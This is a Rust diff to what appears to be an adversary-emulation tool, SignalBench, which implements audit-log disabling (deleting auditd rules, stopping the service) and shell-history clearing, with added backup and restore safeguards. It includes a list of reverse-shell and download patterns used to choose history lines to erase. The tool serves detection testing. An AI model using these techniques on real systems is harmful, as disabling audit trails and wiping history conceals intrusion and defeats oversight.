+            let auditctl_exists =
+                Path::new("/sbin/auditctl").exists() || Path::new("/usr/sbin/auditctl").exists();
+            manipulation_log.push_str(&format!("auditctl available: {auditctl_exists}\n\n"));
+
+            // Backup current audit state.  A method whose original state
+            // cannot be saved is not used, and the state is on disk before
+            // the first change: an interrupted run is put back from it.
+            manipulation_log.push_str("=== Backing Up Original Audit State ===\n");
+            let mut planned: Vec<&str> = Vec::new();
+            let mut original_rules = String::new();
+            let mut reload_file: Option<String> = None;
+            let mut rules_file_backup: Option<String> = None;
+            if is_root {
+                if auditctl_exists {
+                    // The file the cleanup loads them from is made now, while
+                    // they are still loaded: root loads what it says.
+                    let file = format!("{work_dir}/signalbench_restore.rules");
+                    let saved = system.rules().await.and_then(|rules| {
+                        run.write(&file, reload_text(&rules.join("\n")).as_bytes()).map(|()| rules)
+                    });
+                    match saved {
+                        Ok(rules) => {
+                            manipulation_log
+                                .push_str(&format!("Backed up {} audit rules\n", rules.len()));
+                            original_rules = rules.join("\n");
+                            reload_file = Some(file);
+                            planned.push("auditctl_delete_rules");
+                        }
+                        Err(e) => manipulation_log
+                            .push_str(&format!("Rules not saved, so not deleted: {e}\n")),
+                    }
+                }
+                if disable_service && auditd_running {
+                    planned.push("service_stop");
+                }
+                if modify_config && Path::new(&system.rules_file).exists() {
+                    match save_rules_file(&mut run, &system.rules_file, &work_dir) {
+                        Ok(copy) => {
+                            manipulation_log.push_str(&format!("Backed up {}\n", system.rules_file));
+                            rules_file_backup = Some(copy);
+                            planned.push("file_modification");
+                        }
+                        Err(e) => manipulation_log.push_str(&format!(
+                            "{} not saved, so not modified: {e}\n",
+                            system.rules_file
+                        )),
+                    }
+                }
+            } else {
+                planned.push("simulation_only");
+            }
+            let state = serde_json::json!({
+                "timestamp": chrono::Local::now().to_rfc3339(),
+                "auditd_running": auditd_running,
+                "is_root": is_root,
+                "service_was_stopped": planned.contains(&"service_stop"),
+                "original_rules": original_rules,
+                "reload_file": reload_file,
+                "rules_file_backup": rules_file_backup,
+                "methods_used": planned,
+                "disable_service_param": disable_service,
+                "modify_config_param": modify_config,
+            });
+            run.write(&backup_file, format!("{state:#}\n").as_bytes())?;
+            manipulation_log.push('\n');
+
+            // The files are the cleanup's from here on: whatever happens next,
+            // the state saved above is not removed before it is restored.
+            let sim_log = if is_root {
+                None
+            } else {
+                Some(run.create(&format!("{work_dir}/signalbench_audit_simulation.log"))?)
+            };
+            let mut artifacts = vec![format!("{AUDIT_STATE}{backup_file}")];
+            artifacts.extend(run.finish());
+            artifacts.iter().for_each(run_record::register);
+
+            // Audit System Manipulation (only if root); nothing returns an
+            // error from here on
+            let methods_used = if is_root {
+                manipulation_log.push_str("=== Audit Manipulation (ROOT) ===\n");
+                manipulation_log.push_str(&format!("Configuration: disable_service={disable_service}, modify_config={modify_config}\n\n"));
+                system.manipulate(&state, &mut manipulation_log).await
             } else {
                 manipulation_log.push_str("=== NOT RUNNING AS ROOT ===\n");
                 manipulation_log.push_str("Audit manipulation requires root privileges.\n");
                 manipulation_log.push_str("Only creating simulation telemetry.\n\n");
-
-                methods_used.push("simulation_only".to_string());
-
-                let sim_file = "/tmp/signalbench_audit_simulation.log".to_string();
-                artifacts.push(sim_file.clone());
-
-                let mut sim_log = File::create(&sim_file)
-                    .map_err(|e| format!("Failed to create simulation log: {e}"))?;
-                writeln!(sim_log, "=== SignalBench Audit Manipulation Simulation ===")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-                writeln!(sim_log, "NOT running as root - simulation only")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-                writeln!(sim_log, "\nTo perform real manipulation, run as root:")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-                writeln!(sim_log, "  sudo signalbench --technique T1562.002")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-            }
-
-            // Complete backup file with comprehensive tracking
-            let methods_json =
-                serde_json::to_string(&methods_used).unwrap_or_else(|_| "[]".to_string());
-            backup_data = backup_data.replace(
-                "\"service_was_stopped\": false,",
-                &format!("\"service_was_stopped\": {service_was_stopped},"),
-            );
-            backup_data.push_str(&format!("  \"methods_used\": {methods_json},\n"));
-            backup_data.push_str(&format!("  \"backed_up_files\": [\"{backup_file}\"],\n"));
-            backup_data.push_str(&format!(
-                "  \"disable_service_param\": {disable_service},\n"
-            ));
-            backup_data.push_str(&format!("  \"modify_config_param\": {modify_config}\n"));
-            backup_data.push_str("}\n");
-
-            let mut backup = File::create(&backup_file)
-                .map_err(|e| format!("Failed to create backup file: {e}"))?;
-            backup
-                .write_all(backup_data.as_bytes())
-                .map_err(|e| format!("Failed to write backup: {e}"))?;
+                if let Some(mut sim_log) = sim_log {
+                    let _ = writeln!(
+                        sim_log,
+                        "=== SignalBench Audit Manipulation Simulation ===\n\
+                         NOT running as root - simulation only\n\n\
+                         To perform real manipulation, run as root:\n  \
+                         sudo signalbench run T1562.002"
+                    );
+                }
+                vec!["simulation_only".to_string()]
+            };
+            let service_was_stopped = methods_used.iter().any(|m| m == "service_stop");
 
             manipulation_log.push_str("\n=== Audit Manipulation Summary ===\n");
             manipulation_log.push_str(&format!("Methods used: {}\n", methods_used.join(", ")));
@@ -509,20 +603,26 @@ impl AttackTechnique for DisableAuditLogs {
 
             info!("{manipulation_log}");
 
-            let success_msg = if is_root {
+            let (success, success_msg) = if is_root {
                 if methods_used.is_empty() {
-                    format!("WARNING: No manipulation methods succeeded. Check logs. Backup saved to {backup_file}")
+                    let auditctl_present = crate::utils::is_command_available("auditctl").await;
+                    let auditd_active = system
+                        .systemctl(&["is-active", "--quiet", "auditd"])
+                        .await
+                        .map(|o| o.status.success())
+                        .unwrap_or(false);
+                    audit_outcome_without_methods(auditctl_present, auditd_active, &backup_file)
                 } else {
-                    format!("Audit manipulation completed using {} method(s): {}. Service stopped: {}. Backup: {backup_file}", 
-                            methods_used.len(), methods_used.join(", "), service_was_stopped)
+                    (true, format!("Audit manipulation completed using {} method(s): {}. Service stopped: {}. Backup: {backup_file}", 
+                            methods_used.len(), methods_used.join(", "), service_was_stopped))
                 }
             } else {
-                format!("Simulation only (not root). Created telemetry without actual manipulation. Backup: {backup_file}")
+                (true, format!("Simulation only (not root). Created telemetry without actual manipulation. Backup: {backup_file}"))
             };
 
             Ok(SimulationResult {
                 technique_id: self.info().id,
-                success: true,
+                success,
                 message: success_msg,
                 artifacts,
                 cleanup_required: true,
@@ -531,219 +631,164 @@ impl AttackTechnique for DisableAuditLogs {
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            use tokio::process::Command;
+        Box::pin(async move { audit_cleanup(&AuditSystem::host(), artifacts).await })
+    }
+}
 
-            info!("=== Restoring Audit System ===");
+/// Put the audit system back from the state file, then remove the run's
+/// files -- none of them when something was not put back: the backup is all
+/// there is (val110 G-1 audit).
+async fn audit_cleanup(system: &AuditSystem, artifacts: &[String]) -> Result<(), String> {
+    info!("=== Restoring Audit System ===");
+    let state_file = artifacts
+        .iter()
+        .find_map(|a| a.strip_prefix(AUDIT_STATE))
+        .or_else(|| artifacts.iter().map(String::as_str).find(|a| a.ends_with("backup.json")));
+    let files: Vec<String> =
+        artifacts.iter().filter(|a| !a.starts_with(AUDIT_STATE)).cloned().collect();
+    let Some(state_file) = state_file else {
+        return remove_artifacts(&files);
+    };
+    let state: serde_json::Value = fs::read_to_string(state_file)
+        .map_err(|e| e.to_string())
+        .and_then(|c| serde_json::from_str(&c).map_err(|e| e.to_string()))
+        .map_err(|e| format!("cannot read the audit backup {state_file}: {e}"))?;
+    let changed = state["methods_used"]
+        .as_array()
+        .is_some_and(|a| a.iter().any(|m| m != "simulation_only"));
+    if changed {
+        if unsafe { libc::geteuid() } != 0 && system.auditctl == ["auditctl"] {
+            warn!("Run cleanup with sudo to properly restore audit configuration");
+            return Err(format!(
+                "not root: the audit system was not restored; the backup {state_file} is kept"
+            ));
+        }
+        let problems = system.restore(&state).await;
+        if !problems.is_empty() {
+            warn!("Keeping the audit backup {state_file}: it holds what was not restored");
+            return Err(format!("{}; the backup {state_file} is kept", problems.join("; ")));
+        }
+    } else {
+        info!("Simulation only - no restoration needed");
+    }
+    remove_artifacts(&files)?;
+    info!("=== Audit System Restoration Complete ===");
+    Ok(())
+}
 
-            // Find the backup file
-            let backup_file = artifacts
-                .iter()
-                .find(|f| f.contains("backup.json"))
-                .cloned();
+/// Shell history lines T1070.003's 'filter' takes out.
+const HISTORY_PATTERNS: [&str; 10] = [
+    "ssh", "sudo", "wget", "curl", "nc", "bash -i", "/dev/tcp", "base64", "python -c", "perl -e",
+];
 
-            if let Some(backup_path) = backup_file {
-                if Path::new(&backup_path).exists() {
-                    // Read backup to determine restoration method
-                    match fs::read_to_string(&backup_path) {
-                        Ok(backup_content) => {
-                            info!("Reading backup from: {backup_path}");
+/// One history file T1070.003 rewrites.  Its entry -- where the backup is --
+/// is in the run's list, on disk, before the file is touched.
+struct HistoryChange {
+    entries: usize,
+    removed: usize,
+    samples: Vec<String>,
+}
 
-                            // Parse the backup JSON
-                            if let Ok(backup_json) =
-                                serde_json::from_str::<serde_json::Value>(&backup_content)
-                            {
-                                let methods_used = backup_json
-                                    .get("methods_used")
-                                    .and_then(|v| v.as_array())
-                                    .map(|arr| {
-                                        arr.iter()
-                                            .filter_map(|v| v.as_str())
-                                            .map(|s| s.to_string())
-                                            .collect::<Vec<_>>()
-                                    })
-                                    .unwrap_or_default();
+/// Rewrite one history file, its backup in `backup_dir` first.  Only this
+/// user's own regular file in a directory nobody else can change: a link
+/// (~/.bash_history -> /dev/null, or one another user made under a HOME
+/// sudo kept) is left alone.  Ok(None): nothing was touched.  Err: the file
+/// is as it was, or the caller undoes it from the backup recorded.
+fn clear_history_file(
+    path: &str,
+    backup: &str,
+    truncate: bool,
+    record: &mut dyn FnMut() -> Result<(), String>,
+) -> Result<Option<HistoryChange>, String> {
+    use std::os::unix::fs::{MetadataExt, OpenOptionsExt};
+    let meta = fs::symlink_metadata(path).map_err(|e| e.to_string())?;
+    let parent = Path::new(path).parent().unwrap_or(Path::new("/"));
+    if !meta.is_file()
+        || meta.nlink() != 1
+        || meta.uid() != unsafe { libc::geteuid() }
+        || trusted_dir(parent).is_err()
+    {
+        return Ok(None);
+    }
+    // Not always UTF-8 (zsh metafies): bytes in, bytes out
+    let original = fs::read(path).map_err(|e| format!("Failed to read {path}: {e}"))?;
+    let body = original.strip_suffix(b"\n").unwrap_or(&original);
+    let lines: Vec<&[u8]> = if original.is_empty() {
+        Vec::new()
+    } else {
+        body.split(|b| *b == b'\n').collect()
+    };
+    let suspicious = |line: &[u8]| {
+        let text = String::from_utf8_lossy(line);
+        HISTORY_PATTERNS.iter().any(|p| text.contains(p))
+    };
+    let (kept, removed): (Vec<&[u8]>, Vec<&[u8]>) = if truncate {
+        (Vec::new(), lines.clone())
+    } else {
+        lines.iter().copied().partition(|l| !suspicious(l))
+    };
+    let mut content = kept.join(&b'\n');
+    if !content.is_empty() {
+        content.push(b'\n');
+    }
+    drop(
+        crate::safety::workdir::create_private_file(Path::new(backup))
+            .map_err(|e| format!("Failed to backup {path}: {e}"))?,
+    );
+    crate::safety::copy_backup_preserving_times(Path::new(path), Path::new(backup))
+        .map_err(|e| format!("Failed to backup {path}: {e}"))?;
+    record()?;
+    // Truncated and rewritten in place, as the technique is meant to look
+    fs::OpenOptions::new()
+        .write(true)
+        .truncate(true)
+        .custom_flags(libc::O_NOFOLLOW)
+        .open(path)
+        .and_then(|mut f| f.write_all(&content))
+        .map_err(|e| format!("Failed to write modified content to {path}: {e}"))?;
+    Ok(Some(HistoryChange {
+        entries: lines.len(),
+        removed: removed.len(),
+        samples: removed.iter().take(10).map(|l| String::from_utf8_lossy(l).into_owned()).collect(),
+    }))
+}
 
-                                let service_was_stopped = backup_json
-                                    .get("service_was_stopped")
-                                    .and_then(|v| v.as_bool())
-                                    .unwrap_or(false);
+/// Replace a file of the run's own in one rename: a full disk leaves the old
+/// list, never half of one.
+fn rewrite_whole(path: &str, content: &str) -> Result<(), String> {
+    let dir = Path::new(path).parent().unwrap_or(Path::new("/"));
+    tempfile::NamedTempFile::new_in(dir)
+        .and_then(|mut f| f.write_all(content.as_bytes()).map(|()| f))
+        .and_then(|f| f.persist(path).map(drop).map_err(|e| e.error))
+        .map_err(|e| format!("Failed to write {path}: {e}"))
+}
 
-                                let is_root = unsafe { libc::geteuid() == 0 };
-
-                                info!("Detected methods used: {}", methods_used.join(", "));
-                                info!("Service was stopped: {service_was_stopped}");
-
-                                if !is_root {
-                                    warn!("Not running as root - cannot restore audit system");
-                                    warn!("Run cleanup with sudo to properly restore audit configuration");
-                                } else {
-                                    // Restore in reverse order for safety
-
-                                    // Restore file modification if it was done
-                                    if methods_used.contains(&"file_modification".to_string()) {
-                                        info!("\n=== Restoring /etc/audit/audit.rules ===");
-
-                                        if let Some(original_content) = backup_json
-                                            .get("audit_rules_file_content")
-                                            .and_then(|v| v.as_str())
-                                        {
-                                            match File::create("/etc/audit/audit.rules") {
-                                                Ok(mut file) => {
-                                                    match file.write_all(original_content.as_bytes()) {
-                                                        Ok(_) => {
-                                                            info!("[OK] Successfully restored audit.rules file");
-                                                        }
-                                                        Err(e) => warn!("[FAIL] Failed to write restored rules: {e}"),
-                                                    }
-                                                }
-                                                Err(e) => {
-                                                    warn!("[FAIL] Failed to open audit.rules: {e}")
-                                                }
-                                            }
-                                        }
-                                    }
-
-                                    // Restore audit rules if they were deleted
-                                    if methods_used.contains(&"auditctl_delete_rules".to_string()) {
-                                        info!("\n=== Restoring Audit Rules ===");
-
-                                        // First, delete all current malicious rules
-                                        info!("Clearing current (malicious) audit rules...");
-                                        let _ = Command::new("auditctl").arg("-D").output().await;
-
-                                        // Restore original rules
-                                        if let Some(rules_str) = backup_json
-                                            .get("original_rules")
-                                            .and_then(|v| v.as_str())
-                                        {
-                                            let rules: Vec<&str> = rules_str
-                                                .lines()
-                                                .filter(|line| {
-                                                    !line.trim().is_empty()
-                                                        && !line.starts_with("No rules")
-                                                })
-                                                .collect();
-
-                                            if !rules.is_empty() {
-                                                info!("Restoring {} audit rules...", rules.len());
-
-                                                // Write rules to temporary file
-                                                let temp_rules =
-                                                    "/tmp/signalbench_restore_rules.txt";
-                                                if let Ok(mut f) = File::create(temp_rules) {
-                                                    for rule in &rules {
-                                                        let _ = writeln!(f, "{rule}");
-                                                    }
-
-                                                    // Load rules from file
-                                                    match Command::new("auditctl")
-                                                        .args(["-R", temp_rules])
-                                                        .output()
-                                                        .await
-                                                    {
-                                                        Ok(output) => {
-                                                            if output.status.success() {
-                                                                info!("[OK] Successfully restored audit rules");
-                                                            } else {
-                                                                warn!("[FAIL] Failed to restore some audit rules");
-                                                            }
-                                                        }
-                                                        Err(e) => warn!(
-                                                            "[FAIL] Error restoring rules: {e}"
-                                                        ),
-                                                    }
-
-                                                    let _ = fs::remove_file(temp_rules);
-                                                }
-                                            } else {
-                                                info!("No rules to restore (system had no rules)");
-                                            }
-                                        }
-                                    }
-
-                                    // Restart auditd service if it was stopped
-                                    if service_was_stopped {
-                                        info!("\n=== Restarting Auditd Service ===");
-                                        info!("Service was stopped during manipulation - restarting...");
-
-                                        match Command::new("systemctl")
-                                            .args(["start", "auditd"])
-                                            .output()
-                                            .await
-                                        {
-                                            Ok(output) => {
-                                                if output.status.success() {
-                                                    info!("[OK] Successfully restarted auditd service");
-                                                } else {
-                                                    let stderr =
-                                                        String::from_utf8_lossy(&output.stderr);
-                                                    warn!("[FAIL] Failed to restart auditd service: {stderr}");
-                                                }
-                                            }
-                                            Err(e) => warn!("[FAIL] Error restarting service: {e}"),
-                                        }
-                                    }
-
-                                    // Handle simulation-only case
-                                    if methods_used.contains(&"simulation_only".to_string()) {
-                                        info!("Simulation only - no restoration needed");
-                                    }
-
-                                    // Verify audit system is restored
-                                    info!("\n=== Verifying Audit System ===");
-                                    match Command::new("systemctl")
-                                        .args(["is-active", "auditd"])
-                                        .output()
-                                        .await
-                                    {
-                                        Ok(output) => {
-                                            if output.status.success() {
-                                                info!("[OK] Auditd service is active");
-                                            } else {
-                                                warn!("[FAIL] Auditd service is not active");
-                                            }
-                                        }
-                                        Err(e) => warn!("Could not check auditd status: {e}"),
-                                    }
-
-                                    if Path::new("/sbin/auditctl").exists()
-                                        || Path::new("/usr/sbin/auditctl").exists()
-                                    {
-                                        if let Ok(output) =
-                                            Command::new("auditctl").arg("-l").output().await
-                                        {
-                                            let rules_count =
-                                                String::from_utf8_lossy(&output.stdout)
-                                                    .lines()
-                                                    .filter(|line| !line.starts_with("No rules"))
-                                                    .count();
-                                            info!("Current audit rules: {rules_count}");
-                                        }
-                                    }
-                                }
-                            }
-                        }
-                        Err(e) => {
-                            warn!("Failed to read backup file: {e}");
-                        }
-                    }
-                }
+/// Put every history file the run's list names back from its backup.  Err
+/// names each that was not; its backup stays.
+fn restore_histories(list: &str) -> Result<(), String> {
+    let data: serde_json::Value = fs::read_to_string(list)
+        .map_err(|e| e.to_string())
+        .and_then(|c| serde_json::from_str(&c).map_err(|e| e.to_string()))
+        .map_err(|e| format!("cannot read {list}: {e}"))?;
+    let files = data["files_modified"].as_array().cloned().unwrap_or_default();
+    info!("Restoring {} history files from backup...", files.len());
+    let mut problems = Vec::new();
+    for file in &files {
+        let path = file["path"].as_str().unwrap_or_default();
+        let backup = file["backup_path"].as_str().unwrap_or_default();
+        // one rename, with the original's content, mode, group and times
+        match crate::safety::restore_file_backup(Path::new(backup), Path::new(path)) {
+            Ok(()) => info!("  [OK] Restored: {path}"),
+            Err(e) => {
+                warn!("  [FAIL] Failed to restore {path}: {e}");
+                problems.push(format!("{path} not restored from {backup}: {e}"));
             }
-
-            // Clean up artifacts
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
-            }
-
-            info!("=== Audit System Restoration Complete ===");
-            Ok(())
-        })
+        }
+    }
+    if problems.is_empty() {
+        Ok(())
+    } else {
+        Err(problems.join("; "))
     }
 }
 
@@ -755,7 +800,7 @@ impl AttackTechnique for ClearBashHistory {
         Technique {
             id: "T1070.003".to_string(),
             name: "Clear Command History".to_string(),
-            description: "REAL shell history manipulation - backs up and modifies multiple shell history files (.bash_history, .zsh_history, .python_history, etc.) by either truncating them or removing suspicious command patterns. Generates file modification telemetry detectable by EDR systems monitoring history tampering.".to_string(),
+            description: "REAL shell history manipulation - backs up and modifies multiple shell history files (.bash_history, .zsh_history, .python_history, etc.) by either truncating them or removing suspicious command patterns. Only history files of the user running it are changed, their backups and the log are owner-only, and every file is put back at cleanup or when the run ends in an error. Generates file modification telemetry detectable by EDR systems monitoring history tampering.".to_string(),
             category: "defense_evasion".to_string(),
             parameters: vec![
                 TechniqueParameter {
@@ -770,18 +815,13 @@ impl AttackTechnique for ClearBashHistory {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            use std::os::unix::fs::PermissionsExt;
-            use uuid::Uuid;
-
             let session_id = Uuid::new_v4().to_string()[..8].to_string();
-            let backup_dir = format!("/tmp/signalbench_history_backup_{session_id}");
-            let clear_log = format!("/tmp/signalbench_history_clear_{session_id}.log");
-            let artifacts_json = format!("/tmp/signalbench_history_artifacts_{session_id}.json");
 
             let clear_method = config
                 .parameters
@@ -810,46 +850,26 @@ impl AttackTechnique for ClearBashHistory {
                     message: format!(
                         "DRY RUN: Would clear history files using method {clear_method}"
                     ),
-                    artifacts: vec![backup_dir, clear_log, artifacts_json],
+                    artifacts: vec!["/tmp/signalbench_history_backup_<random>".to_string()],
                     cleanup_required: false,
                 });
             }
 
-            // Create backup directory
-            fs::create_dir_all(&backup_dir)
-                .map_err(|e| format!("Failed to create backup directory: {e}"))?;
+            // The backups, the list of them and the log, which quotes removed
+            // lines, are this user's alone (rc safety S8: root's history
+            // lines were in a 0644 log in /tmp).
+            let mut run = RunFiles::new();
+            let backup_dir = run.dir(None, "/tmp/signalbench_history_backup")?;
+            let clear_log = format!("{backup_dir}/signalbench_history_clear_{session_id}.log");
+            let artifacts_json = format!("{backup_dir}/signalbench_history_artifacts_{session_id}.json");
             info!("Created backup directory: {backup_dir}");
+            let mut log_file = RunLog::new(run.create(&clear_log)?);
 
-            let mut log_file =
-                File::create(&clear_log).map_err(|e| format!("Failed to create log file: {e}"))?;
-
-            writeln!(
-                log_file,
-                "=== SignalBench T1070.003 Clear Command History ==="
-            )
-            .map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "Session ID: {session_id}")
-                .map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "Timestamp: {}", chrono::Local::now().to_rfc3339())
-                .map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "Clear method: {clear_method}")
-                .map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "Backup directory: {backup_dir}\n")
-                .map_err(|e| format!("Failed to write: {e}"))?;
-
-            // Suspicious patterns to filter
-            let suspicious_patterns = [
-                "ssh",
-                "sudo",
-                "wget",
-                "curl",
-                "nc",
-                "bash -i",
-                "/dev/tcp",
-                "base64",
-                "python -c",
-                "perl -e",
-            ];
+            writeln!(log_file, "=== SignalBench T1070.003 Clear Command History ===").unwrap();
+            writeln!(log_file, "Session ID: {session_id}").unwrap();
+            writeln!(log_file, "Timestamp: {}", chrono::Local::now().to_rfc3339()).unwrap();
+            writeln!(log_file, "Clear method: {clear_method}").unwrap();
+            writeln!(log_file, "Backup directory: {backup_dir}\n").unwrap();
 
             let mut artifacts_data = serde_json::json!({
                 "session_id": session_id,
@@ -858,155 +878,77 @@ impl AttackTechnique for ClearBashHistory {
                 "backup_directory": backup_dir,
                 "files_modified": [],
             });
+            run.write(&artifacts_json, artifacts_data.to_string().as_bytes())?;
+            run.before_a_change();
 
             let mut total_files_modified = 0;
             let mut total_entries_removed = 0;
-
-            writeln!(log_file, "=== Processing History Files ===\n")
-                .map_err(|e| format!("Failed to write: {e}"))?;
+            writeln!(log_file, "=== Processing History Files ===\n").unwrap();
 
             for history_path in &history_files {
-                if !Path::new(history_path).exists() {
-                    writeln!(log_file, "[SKIP] Skipping {history_path} (does not exist)")
-                        .map_err(|e| format!("Failed to write: {e}"))?;
+                if fs::symlink_metadata(history_path).is_err() {
+                    writeln!(log_file, "[SKIP] Skipping {history_path} (does not exist)").unwrap();
                     continue;
                 }
-
                 let file_name = Path::new(history_path)
                     .file_name()
                     .and_then(|n| n.to_str())
                     .unwrap_or("unknown");
-
-                writeln!(log_file, "Processing: {history_path}")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-
-                // Read original content
-                let original_content = fs::read_to_string(history_path)
-                    .map_err(|e| format!("Failed to read {history_path}: {e}"))?;
-                let original_lines: Vec<&str> = original_content.lines().collect();
-                let original_count = original_lines.len();
-
-                // Get original permissions
-                let metadata = fs::metadata(history_path)
-                    .map_err(|e| format!("Failed to get metadata: {e}"))?;
-                let original_perms = metadata.permissions().mode();
-
-                // Backup the file
                 let backup_path = format!("{backup_dir}/{file_name}");
-                fs::copy(history_path, &backup_path)
-                    .map_err(|e| format!("Failed to backup {history_path}: {e}"))?;
+                writeln!(log_file, "Processing: {history_path}").unwrap();
+                writeln!(
+                    log_file,
+                    "  Method: {}",
+                    if clear_method == "truncate" { "Truncating to 0 bytes" } else { "Filtering suspicious patterns" }
+                )
+                .unwrap();
 
-                writeln!(log_file, "  [OK] Backed up to: {backup_path}")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-                writeln!(log_file, "  Original entries: {original_count}")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-                writeln!(log_file, "  Original permissions: {original_perms:o}")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-
-                // Modify the history file
-                let (modified_content, entries_removed, removed_samples) =
-                    if clear_method == "truncate" {
-                        // Truncate to empty
-                        writeln!(log_file, "  Method: Truncating to 0 bytes")
-                            .map_err(|e| format!("Failed to write: {e}"))?;
-                        (
-                            String::new(),
-                            original_count,
-                            original_lines
-                                .iter()
-                                .take(10)
-                                .map(|s| s.to_string())
-                                .collect::<Vec<_>>(),
-                        )
-                    } else {
-                        // Filter suspicious patterns
-                        writeln!(log_file, "  Method: Filtering suspicious patterns")
-                            .map_err(|e| format!("Failed to write: {e}"))?;
-
-                        let mut removed = Vec::new();
-                        let filtered_lines: Vec<&str> = original_lines
-                            .iter()
-                            .filter(|line| {
-                                let is_suspicious = suspicious_patterns
-                                    .iter()
-                                    .any(|pattern| line.contains(pattern));
-
-                                if is_suspicious && removed.len() < 10 {
-                                    removed.push(line.to_string());
-                                }
-
-                                !is_suspicious
-                            })
-                            .copied()
-                            .collect();
-
-                        let new_content = filtered_lines.join("\n");
-                        let removed_count = original_count - filtered_lines.len();
-
-                        (new_content, removed_count, removed)
-                    };
-
-                // Write modified content back
-                fs::write(history_path, &modified_content)
-                    .map_err(|e| format!("Failed to write modified content: {e}"))?;
-
-                // Restore original permissions
-                fs::set_permissions(history_path, fs::Permissions::from_mode(original_perms))
-                    .map_err(|e| format!("Failed to set permissions: {e}"))?;
-
-                writeln!(log_file, "  [OK] Modified history file")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-                writeln!(log_file, "  Entries removed: {entries_removed}")
-                    .map_err(|e| format!("Failed to write: {e}"))?;
-
-                if !removed_samples.is_empty() {
-                    writeln!(log_file, "  Sample of removed entries (first 10):")
-                        .map_err(|e| format!("Failed to write: {e}"))?;
-                    for (idx, entry) in removed_samples.iter().enumerate() {
-                        writeln!(log_file, "    [{idx}] {entry}")
-                            .map_err(|e| format!("Failed to write: {e}"))?;
+                let mut record = || -> Result<(), String> {
+                    if let Some(files) = artifacts_data["files_modified"].as_array_mut() {
+                        files.push(serde_json::json!({ "path": history_path, "backup_path": backup_path }));
+                    }
+                    rewrite_whole(&artifacts_json, &artifacts_data.to_string())
+                };
+                match clear_history_file(history_path, &backup_path, clear_method == "truncate", &mut record) {
+                    Ok(None) => {
+                        writeln!(log_file, "[SKIP] {history_path} is not this user's own regular file, or another user can change its directory\n").unwrap();
+                    }
+                    Ok(Some(change)) => {
+                        writeln!(log_file, "  [OK] Backed up to: {backup_path}").unwrap();
+                        writeln!(log_file, "  Original entries: {}", change.entries).unwrap();
+                        writeln!(log_file, "  [OK] Modified history file").unwrap();
+                        writeln!(log_file, "  Entries removed: {}", change.removed).unwrap();
+                        if !change.samples.is_empty() {
+                            writeln!(log_file, "  Sample of removed entries (first 10):").unwrap();
+                            for (idx, entry) in change.samples.iter().enumerate() {
+                                writeln!(log_file, "    [{idx}] {entry}").unwrap();
+                            }
+                        }
+                        writeln!(log_file).unwrap();
+                        total_files_modified += 1;
+                        total_entries_removed += change.removed;
+                    }
+                    Err(e) => {
+                        // Every file changed so far goes back now (rc safety
+                        // S14).  What could not go back keeps its backup.
+                        let undone = restore_histories(&artifacts_json);
+                        if let Err(left) = undone {
+                            let kept = run.finish();
+                            warn!("Keeping the history backups: {}", kept.join(", "));
+                            return Err(format!("{e}; not everything was undone: {left}; backups in {backup_dir}"));
+                        }
+                        run_record::undone();
+                        return Err(format!("{e}; the history files changed before it were put back"));
                     }
                 }
-
-                writeln!(log_file).map_err(|e| format!("Failed to write: {e}"))?;
-
-                // Track in artifacts
-                if let Some(files) = artifacts_data["files_modified"].as_array_mut() {
-                    files.push(serde_json::json!({
-                        "path": history_path,
-                        "backup_path": backup_path,
-                        "original_count": original_count,
-                        "entries_removed": entries_removed,
-                        "permissions": format!("{:o}", original_perms),
-                    }));
-                }
-
-                total_files_modified += 1;
-                total_entries_removed += entries_removed;
             }
 
-            writeln!(log_file, "\n=== Summary ===").map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "Files modified: {total_files_modified}")
-                .map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "Total entries removed: {total_entries_removed}")
-                .map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "Clear method used: {clear_method}")
-                .map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "\nAll original files backed up to: {backup_dir}")
-                .map_err(|e| format!("Failed to write: {e}"))?;
-            writeln!(log_file, "Cleanup will restore all files from backup.")
-                .map_err(|e| format!("Failed to write: {e}"))?;
-
-            // Save artifacts JSON
-            let mut artifacts_file = File::create(&artifacts_json)
-                .map_err(|e| format!("Failed to create artifacts file: {e}"))?;
-            artifacts_file
-                .write_all(
-                    serde_json::to_string_pretty(&artifacts_data)
-                        .map_err(|e| format!("Failed to serialise artifacts: {e}"))?
-                        .as_bytes(),
-                )
-                .map_err(|e| format!("Failed to write artifacts: {e}"))?;
+            writeln!(log_file, "\n=== Summary ===").unwrap();
+            writeln!(log_file, "Files modified: {total_files_modified}").unwrap();
+            writeln!(log_file, "Total entries removed: {total_entries_removed}").unwrap();
+            writeln!(log_file, "Clear method used: {clear_method}").unwrap();
+            writeln!(log_file, "\nAll original files backed up to: {backup_dir}").unwrap();
+            writeln!(log_file, "Cleanup will restore all files from backup.").unwrap();
 
             info!("Modified {total_files_modified} history files, removed {total_entries_removed} entries");
             info!("Comprehensive log: {clear_log}");
@@ -1015,8 +957,8 @@ impl AttackTechnique for ClearBashHistory {
             Ok(SimulationResult {
                 technique_id: self.info().id,
                 success: true,
-                message: format!("Successfully modified {total_files_modified} history files using method '{clear_method}'. Removed {total_entries_removed} entries. Backups in {backup_dir}"),
